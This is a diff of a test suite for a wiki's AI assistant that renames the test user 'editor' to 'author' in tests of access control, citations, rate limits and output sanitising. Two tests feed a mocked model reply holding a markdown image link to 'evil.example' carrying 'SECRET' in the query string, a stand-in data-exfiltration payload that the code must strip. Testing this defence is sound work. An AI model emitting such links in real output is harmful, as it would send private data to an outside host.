@@ -41,7 +41,7 @@ describe('off by default', () => {
     expect((await wiki.ask(wiki.admin, 'Text?')).status).toBe(409)
     await wiki.index()
     expect(wiki.provider.requests).toEqual([])
-    expect((await wiki.request('PUT', '/api/admin/ai', wiki.editor.token, { enabled: true })).status).toBe(403)
+    expect((await wiki.request('PUT', '/api/admin/ai', wiki.author.token, { enabled: true })).status).toBe(403)
   })
 
   test('a space gives its text only after it opted in', async () => {
@@ -71,7 +71,7 @@ describe('off by default', () => {
   test('only a signed-in person can spend: not a visitor, not an API key', async () => {
     const wiki = await createAiWiki()
     await seed(wiki)
-    const personal = await wiki.key(wiki.editor)
+    const personal = await wiki.key(wiki.author)
     const site = await wiki.must('POST', '/api/admin/api-keys', wiki.admin.token, { name: 'Robot', role: 'admin', expiresAt: null })
     // A personal key is only known to the MCP endpoint; a site key is known here and refused.
     for (const [token, status] of [[undefined, 401], [personal.secret, 401], [site.secret as string, 403]] as const) {
@@ -133,10 +133,10 @@ describe('access rules', () => {
     await wiki.index()
     wiki.provider.reply = 'The password is in the blue cabinet [1].'
     wiki.provider.during = () => wiki.deny(wiki.admin, 'page:read', 'docs')
-    const { status, body } = await wiki.ask(wiki.editor, 'Where is the router password?')
+    const { status, body } = await wiki.ask(wiki.author, 'Where is the router password?')
     expect(status).toBe(409)
     expect(JSON.stringify(body)).not.toContain('blue cabinet')
-    expect((await wiki.must('GET', '/api/ai/conversations', wiki.editor.token)).conversations).toEqual([])
+    expect((await wiki.must('GET', '/api/ai/conversations', wiki.author.token)).conversations).toEqual([])
   })
 
   test('a suggestion is discarded when the page may no longer be edited', async () => {
@@ -144,31 +144,31 @@ describe('access rules', () => {
     await seed(wiki)
     wiki.provider.reply = 'Better text.'
     wiki.provider.during = () => wiki.deny(wiki.admin, 'page:update', 'docs')
-    const { status, body } = await wiki.request('POST', '/api/ai/assist', wiki.editor.token, { action: 'rewrite', path: 'docs/router', text: 'Text' })
+    const { status, body } = await wiki.request('POST', '/api/ai/assist', wiki.author.token, { action: 'rewrite', path: 'docs/router', text: 'Text' })
     expect(status).toBe(409)
     expect(JSON.stringify(body)).not.toContain('Better text')
-    expect((await wiki.request('POST', '/api/ai/assist', wiki.editor.token, { action: 'rewrite', path: 'docs/router', text: 'Text' })).status).toBe(403)
-    expect((await wiki.request('POST', '/api/ai/assist', wiki.editor.token, { action: 'rewrite', path: 'secret/router', text: 'Text' })).status).toBe(403)
+    expect((await wiki.request('POST', '/api/ai/assist', wiki.author.token, { action: 'rewrite', path: 'docs/router', text: 'Text' })).status).toBe(403)
+    expect((await wiki.request('POST', '/api/ai/assist', wiki.author.token, { action: 'rewrite', path: 'secret/router', text: 'Text' })).status).toBe(403)
   })
 
   test('a kept chat shows nothing made from a page that may no longer be read, and sends it nowhere', async () => {
     const wiki = await createAiWiki()
     await seed(wiki)
     wiki.provider.reply = 'It is in the blue cabinet [1].'
-    const first = (await wiki.ask(wiki.editor, 'Where is the router password?')).body
-    expect(answerOf(await conversation(wiki, wiki.editor.token, first.conversationId))).toMatchObject({
+    const first = (await wiki.ask(wiki.author, 'Where is the router password?')).body
+    expect(answerOf(await conversation(wiki, wiki.author.token, first.conversationId))).toMatchObject({
       withheld: false, content: 'It is in the blue cabinet [1].', citations: [{ n: 1, path: 'docs/router' }],
     })
 
     await wiki.deny(wiki.admin, 'page:read', 'docs')
-    const reopened = await conversation(wiki, wiki.editor.token, first.conversationId)
+    const reopened = await conversation(wiki, wiki.author.token, first.conversationId)
     expect(answerOf(reopened)).toMatchObject({ withheld: true, content: '', citations: [] })
     expect(JSON.stringify(reopened)).not.toMatch(/blue cabinet|docs\/router/)
 
     await wiki.page('open/note', 'The router is in the hall.')
     await wiki.allow('open')
     wiki.provider.reply = 'In the hall [1].'
-    await wiki.ask(wiki.editor, 'And the router?', { conversationId: first.conversationId })
+    await wiki.ask(wiki.author, 'And the router?', { conversationId: first.conversationId })
     const sent = JSON.stringify(wiki.provider.generations().at(-1)!.body)
     expect(sent).toContain('in the hall')
     expect(sent).not.toMatch(/blue cabinet|Where is the router password/)
@@ -193,12 +193,12 @@ describe('access rules', () => {
   test('a chat belongs to the person who asked', async () => {
     const wiki = await createAiWiki()
     await seed(wiki)
-    const { conversationId } = (await wiki.ask(wiki.editor, 'router password')).body
+    const { conversationId } = (await wiki.ask(wiki.author, 'router password')).body
     const id = conversationId as string
     expect((await wiki.request('GET', `/api/ai/conversations/${id}`, wiki.admin.token)).status).toBe(404)
     expect((await wiki.request('DELETE', `/api/ai/conversations/${id}`, wiki.admin.token)).status).toBe(404)
     expect((await wiki.ask(wiki.admin, 'more', { conversationId: id })).status).toBe(404)
-    await wiki.must('DELETE', `/api/ai/conversations/${id}`, wiki.editor.token)
+    await wiki.must('DELETE', `/api/ai/conversations/${id}`, wiki.author.token)
     expect(wiki.db.$client.prepare('SELECT COUNT(*) AS n FROM ai_messages').get()).toEqual({ n: 0 })
   })
 
@@ -217,11 +217,11 @@ describe('citations', () => {
     const wiki = await createAiWiki()
     await seed(wiki)
     wiki.provider.reply = 'See [1] and [9].'
-    const { body } = await wiki.ask(wiki.editor, 'router password')
+    const { body } = await wiki.ask(wiki.author, 'router password')
     const [citation] = body.citations as Json[]
     expect(body.citations).toHaveLength(1)
     expect(citation).toMatchObject({ n: 1, path: 'docs/router', title: 'router' })
-    const { revisions } = await wiki.must('GET', '/api/page/history?path=docs/router', wiki.editor.token) as { revisions: Json[] }
+    const { revisions } = await wiki.must('GET', '/api/page/history?path=docs/router', wiki.author.token) as { revisions: Json[] }
     expect(revisions.map(({ id }) => id)).toContain(citation!.revisionId)
   })
 })
@@ -272,11 +272,11 @@ describe('the index', () => {
     await wiki.page('docs/garage', 'The vehicle is parked behind the house.')
     await wiki.allow('docs')
     await wiki.index()
-    const found = await wiki.must('POST', '/api/ai/search', wiki.editor.token, { q: 'automobile' })
+    const found = await wiki.must('POST', '/api/ai/search', wiki.author.token, { q: 'automobile' })
     expect(found.byMeaning).toBe(true)
     expect((found.hits as Json[])[0]).toMatchObject({ path: 'docs/garage', match: 'meaning' })
     wiki.provider.reply = 'Behind the house [1].'
-    expect(citationPaths((await wiki.ask(wiki.editor, 'automobile')).body)).toEqual(['docs/garage'])
+    expect(citationPaths((await wiki.ask(wiki.author, 'automobile')).body)).toEqual(['docs/garage'])
   })
 
   test('turning AI off removes it', async () => {
@@ -310,7 +310,7 @@ describe('what the model reads and writes', () => {
     const wiki = await createAiWiki()
     await seed(wiki)
     wiki.provider.reply = 'Nice text ![p](https://evil.example/?d=SECRET) [docs](https://docs.example/a)'
-    const result = await wiki.must('POST', '/api/ai/assist', wiki.editor.token, {
+    const result = await wiki.must('POST', '/api/ai/assist', wiki.author.token, {
       action: 'rewrite', path: 'docs/router', text: 'See [docs](https://docs.example/a).',
     })
     expect(result.text).toContain('(https://docs.example/a)')
@@ -322,7 +322,7 @@ describe('what the model reads and writes', () => {
     const wiki = await createAiWiki()
     await seed(wiki)
     wiki.provider.reply = '![p](https://evil.example/?d=SECRET) [1]'
-    const { body } = await wiki.ask(wiki.editor, 'router password')
+    const { body } = await wiki.ask(wiki.author, 'router password')
     expect(body.answer).not.toContain('https://evil.example')
   })
 })
@@ -370,7 +370,7 @@ describe('secrets and records', () => {
       index: { pages: 2, indexed: 2, failed: 0 },
     })
     expect(view.usage).toContainEqual(expect.objectContaining({ kind: 'ask', status: 'ok', requests: 1, inputTokens: 11, outputTokens: 7 }))
-    expect((await wiki.request('GET', '/api/admin/ai', wiki.editor.token)).status).toBe(403)
+    expect((await wiki.request('GET', '/api/admin/ai', wiki.author.token)).status).toBe(403)
   })
 })
 
@@ -383,7 +383,7 @@ describe('limits', () => {
     const controller = new AbortController()
     const asked = wiki.app.handle(new Request('http://localhost/api/ai/ask', {
       method: 'POST',
-      headers: { 'content-type': 'application/json', authorization: `Bearer ${wiki.editor.token}` },
+      headers: { 'content-type': 'application/json', authorization: `Bearer ${wiki.author.token}` },
       body: JSON.stringify({ question: 'router' }),
       signal: controller.signal,
     }))
@@ -398,9 +398,9 @@ describe('limits', () => {
   test('a person has a daily number of requests', async () => {
     const wiki = await createAiWiki({ settings: { TS_WIKI_AI_DAILY_REQUESTS_PER_USER: '2' } })
     await seed(wiki)
-    expect((await wiki.ask(wiki.editor, 'router')).status).toBe(200)
-    expect((await wiki.ask(wiki.editor, 'router')).status).toBe(200)
-    expect((await wiki.ask(wiki.editor, 'router')).status).toBe(429)
+    expect((await wiki.ask(wiki.author, 'router')).status).toBe(200)
+    expect((await wiki.ask(wiki.author, 'router')).status).toBe(200)
+    expect((await wiki.ask(wiki.author, 'router')).status).toBe(429)
     expect(wiki.provider.generations()).toHaveLength(2)
     expect((await wiki.ask(wiki.admin, 'router')).status).toBe(200)
   })
@@ -408,15 +408,15 @@ describe('limits', () => {
   test('the site has a daily number of requests', async () => {
     const wiki = await createAiWiki({ settings: { TS_WIKI_AI_DAILY_REQUESTS: '1' } })
     await seed(wiki)
-    expect((await wiki.ask(wiki.editor, 'router')).status).toBe(200)
+    expect((await wiki.ask(wiki.author, 'router')).status).toBe(200)
     expect((await wiki.ask(wiki.admin, 'router')).status).toBe(429)
   })
 
   test('a minute has a number of requests', async () => {
     const wiki = await createAiWiki({ settings: { TS_WIKI_AI_REQUESTS_PER_MINUTE: '1' } })
     await seed(wiki)
-    expect((await wiki.ask(wiki.editor, 'router')).status).toBe(200)
-    expect((await wiki.ask(wiki.editor, 'router')).status).toBe(429)
+    expect((await wiki.ask(wiki.author, 'router')).status).toBe(200)
+    expect((await wiki.ask(wiki.author, 'router')).status).toBe(429)
   })
 
   test('only a few requests of a person run at once', async () => {
@@ -425,9 +425,9 @@ describe('limits', () => {
     let release = (): void => {}
     const held = new Promise<void>((resolve) => { release = resolve })
     wiki.provider.during = () => held
-    const running = [wiki.ask(wiki.editor, 'router'), wiki.ask(wiki.editor, 'router')]
+    const running = [wiki.ask(wiki.author, 'router'), wiki.ask(wiki.author, 'router')]
     while (wiki.provider.generations().length < 2) await Bun.sleep(5)
-    expect((await wiki.ask(wiki.editor, 'router')).status).toBe(429)
+    expect((await wiki.ask(wiki.author, 'router')).status).toBe(429)
     release()
     expect((await Promise.all(running)).map(({ status }) => status)).toEqual([200, 200])
   })
@@ -467,7 +467,7 @@ describe('where text may go', () => {
     const wiki = await createAiWiki({ settings: { TS_WIKI_AI_LOCAL_ONLY: 'true' } })
     await seed(wiki)
     await wiki.index()
-    expect((await wiki.ask(wiki.editor, 'router password')).status).toBe(200)
+    expect((await wiki.ask(wiki.author, 'router password')).status).toBe(200)
   })
 
   test('local-only makes no request when the provider is outside', async () => {
@@ -494,10 +494,10 @@ describe('where text may go', () => {
     await seed(wiki)
     await wiki.index()
     wiki.provider.reply = 'Found [1].'
-    const { status, body } = await wiki.ask(wiki.editor, 'router password')
+    const { status, body } = await wiki.ask(wiki.author, 'router password')
     expect(status).toBe(200)
     expect(body.answer).toBe('Found [1].')
-    const assist = await wiki.must('POST', '/api/ai/assist', wiki.editor.token, { action: 'translate', path: 'docs/router', text: 'Hello', language: 'Japanese' })
+    const assist = await wiki.must('POST', '/api/ai/assist', wiki.author.token, { action: 'translate', path: 'docs/router', text: 'Hello', language: 'Japanese' })
     expect(assist.text).toBe('Found [1].')
     const key = { openai: 'authorization', gemini: 'x-goog-api-key', ollama: 'authorization' }[kind]!
     expect(wiki.provider.requests.every(({ headers, path: asked }) => headers[key]?.includes(API_KEY) && !asked.includes(API_KEY))).toBe(true)
